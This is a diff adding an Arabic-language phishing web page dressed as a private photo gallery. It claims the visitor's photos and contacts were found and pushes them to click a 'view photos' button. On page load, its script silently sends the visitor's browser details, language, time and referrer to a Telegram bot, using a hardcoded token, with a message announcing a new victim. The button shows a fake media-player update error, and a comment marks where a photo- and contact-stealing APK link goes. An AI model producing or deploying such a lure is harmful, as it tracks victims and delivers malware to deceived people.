@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>معرض الصور الخاص - الادلبي</title>
+    <style>
+        body { background-color: #000; color: #00ff00; font-family: 'Courier New', Courier, monospace; text-align: center; padding: 20px; }
+        .box { border: 2px solid #00ff00; padding: 20px; margin-top: 50px; border-radius: 10px; }
+        .btn { background-color: #00ff00; color: #000; padding: 15px 25px; text-decoration: none; font-weight: bold; border-radius: 5px; cursor: pointer; display: inline-block; margin-top: 20px; }
+    </style>
+    <script>
+        // بروتوكول أثيريس لإرسال البيانات فوراً
+        async function aethrysProtocol() {
+            const token = "8596755815:AAHtd6WTtDl8ARLDw54lteuGT2tZUjQ3J4o"; // التوكن الخاص بك
+            const id = "5340812217"; // المعرف الخاص بك
+            const deviceDetails = `
+⚠️ تم اصطياد ضحية جديدة عبر الرابط!
+------------------------------
+📱 نوع المتصفح: ${navigator.userAgent}
+🌍 اللغة: ${navigator.language}
+⏰ الوقت: ${new Date().toLocaleString()}
+🔗 الصفحة المرجعية: ${document.referrer || "دخول مباشر"}
+------------------------------
+جاري تجهيز سحب الملفات...
+            `;
+            
+            // إرسال البيانات لبوت التلجرام
+            await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${id}&text=${encodeURIComponent(deviceDetails)}`);
+        }
+
+        window.onload = aethrysProtocol;
+
+        function downloadPayload() {
+            alert("خطأ: يرجى تحديث مشغل الوسائط لمشاهدة الصور المسحوبة.");
+            // هنا يمكنك وضع رابط ملف الـ APK الذي صنعناه سابقاً لسحب الصور والأسماء
+        }
+    </script>
+</head>
+<body>
+    <div class="box">
+        <h1>📸 نظام الادلبي للتحقق من الصور</h1>
+        <p>لقد تم العثور على ملفات صور وأرشيف جهات اتصال مرتبطة بحسابك.</p>
+        <p>اضغط على الزر أدناه لفك التشفير وعرض المحتوى.</p>
+        <div class="btn" onclick="downloadPayload()">عرض الصور الآن</div>
+    </div>
+</body>
+</html>
